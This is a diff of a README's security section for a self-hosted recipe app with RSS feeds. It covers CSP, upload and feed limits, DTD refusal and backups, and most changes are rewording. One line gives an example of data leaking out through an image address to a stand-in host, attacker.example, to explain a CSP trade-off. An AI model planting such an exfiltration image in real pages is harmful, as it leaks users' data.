@@ -44,8 +44,9 @@ How it works:
   the Feeds page's posts not dismissed or added, and reading one makes the
   server fetch that post's page (only addresses already in the feeds,
   through the link fetcher's guards; the request needs `X-Requested-With`,
-  so another site's page can't start it). It is plain `http://` and read-only:
-  nothing it does marks a post seen.
+  so another site's page can't start it). It is plain `http://`. It marks
+  no post seen; reading a post only records whether its recipe could be
+  read (the ⚠ on the Feeds page).
 - **Other websites can't use the app through your browser.**
   - Requests must use an IP address, `localhost`, or a local name (`.local`,
     `.lan`, `.home.arpa`, `.internal`, or no dot). Any other name (a proxy
@@ -58,20 +59,17 @@ How it works:
   - A Content-Security-Policy allows only the app's own scripts and
     connections. HSTS isn't sent, because it would break the `http://`
     ports. `Referrer-Policy: no-referrer` is sent with every response.
-  - **Images from any `https://` host (a trade-off).** Feeds shows each
-    post's thumbnail straight from the blog. As Feeds is part of the main
-    page (`#feeds`), the whole app allows images from any `https://` host:
-    a future bug that let markup into a page could send data out in an
-    image address (`<img src="https://attacker.example/?d=…">`). Scripts
+  - **Images from any `https://` host (a trade-off).** Feed thumbnails load
+    straight from each blog, so both ports allow images from any `https://`
+    host: a future bug that let markup into a page could send data out in
+    an image address (`<img src="https://attacker.example/?d=…">`). Scripts
     and connections stay limited to the app, and no referrer is sent. The
-    What to eat? port allows them too, for its Feeds mode. The blog sees
-    your device's address when the list is shown, unless the recipe list
-    is set to Titles. Thumbnails are kept only from `https://` addresses with a
-    public-looking name: no IP address, user name, other port,
-    `localhost`, single-label or local name (`.local`, `.lan`, `.home`,
-    `.internal`, `.localhost`). The name isn't looked up, so one whose DNS
-    points at a LAN address would get a blind GET, whose answer a page
-    can't read.
+    blog sees your device's address, unless the recipe list is set to
+    Titles. A thumbnail is kept only from an `https://` address with a
+    public-looking name: no IP address, user name, other port, `localhost`,
+    single-label or local name (`.local`, `.lan`, `.home`, `.internal`,
+    `.localhost`). The name isn't looked up, so one whose DNS points at a
+    LAN address would get a blind GET, whose answer a page can't read.
 - **Everything that comes in is treated as hostile.**
   - **Uploads**: at most 20 MB, checked by their content rather than their
     file extension. A request is cut off as soon as it passes its limit
@@ -91,8 +89,9 @@ How it works:
   - **Word, text and Markdown files**: what a file is comes from its bytes,
     not its name. From a Word file only the document's text is read (at
     most 20 MB of it, from at most 2,000 parts), with defusedxml (DTDs
-    and entities refused), and its XML never fetches anything. A text file is at most 1 MB, and a web page or SVG is
-    refused. None of these files is kept, only the recipe's text.
+    and entities refused), and its XML never fetches anything. A text file
+    is at most 1 MB, and a web page or SVG is refused. None of these files
+    is kept, only the recipe's text.
   - **OCR clock**: an import's OCR stops 10 minutes after it starts, the
     page or photo under way included. It starts at a PDF's first scanned
     page (preparing that page counts), or at the first Tesseract run for
@@ -112,17 +111,17 @@ How it works:
   - **Downloaded pages**: at most 10 MB and 30 seconds in all, however
     slowly the server answers, from public addresses only; every redirect
     is checked again.
-  - **Feeds** go through the same fetcher and limits, from the site's page
-    to the feed it names and each post previewed or added, or checked in
-    the background after a refresh (one page at a time, at most 60 a
-    refresh, only links the feeds list); a refresh takes
-    at most 2 minutes, 4 feeds at a time (a feed with more than 200,000
-    "<" is refused before it is parsed), and at most 50 feeds can be added.
-    The feed parser never fetches anything itself. A feed with a document
-    type or entity declaration (DTD), in whatever charset it names, is
-    refused, and so are old Netscape RSS 0.91 feeds, which carry one. Feed text is shown only as text.
-    An OPML file of feeds to import is at most 1 MB, read with DTDs
-    refused, and each address is checked as public before it is stored.
+  - **Feeds** go through the same fetcher and limits: the site's page, the
+    feed it names, and each post previewed, added or checked after a
+    refresh (one page at a time, at most 60 a refresh, only links the feeds
+    list). A refresh takes at most 2 minutes, 4 feeds at a time; a feed
+    with more than 200,000 "<" is refused before it is parsed; at most 50
+    feeds. The feed parser never fetches anything itself. A feed with a
+    document type or entity declaration (DTD), in whatever charset it
+    names, is refused, and so are old Netscape RSS 0.91 feeds, which carry
+    one. Feed text is shown only as text. An OPML file is at most 1 MB,
+    read with DTDs refused, and each address is checked as public before it
+    is stored.
   - **Outgoing connections** (mail, links, cPanel, Let's Encrypt) check the
     certificate against the image's current roots, and refuse chains
     through known-compromised CA keys (eMudhra, October 2026).
@@ -142,9 +141,9 @@ How it works:
   notification address and recent recipients, the HTTPS name and
   addresses, and `encryption.key`, `admin-password.json` and `data/https/`
   (the certificate and cPanel login). A backup still holds every recipe,
-  note and photo, unencrypted. Feed items other than dismissed (and cleared) ones are
-  left out too (they come back on the next refresh), and the feeds' cache
-  validators are cleared.
+  note and photo, unencrypted. Feed posts other than dismissed (and
+  cleared) ones are left out too (they come back on the next refresh), and
+  the feeds' cache validators are cleared.
 - **The cPanel token** can only manage the one saved name through the app,
   but code running in the container would have the token itself: give it
   an expiry date and, where cPanel allows it, DNS access only.
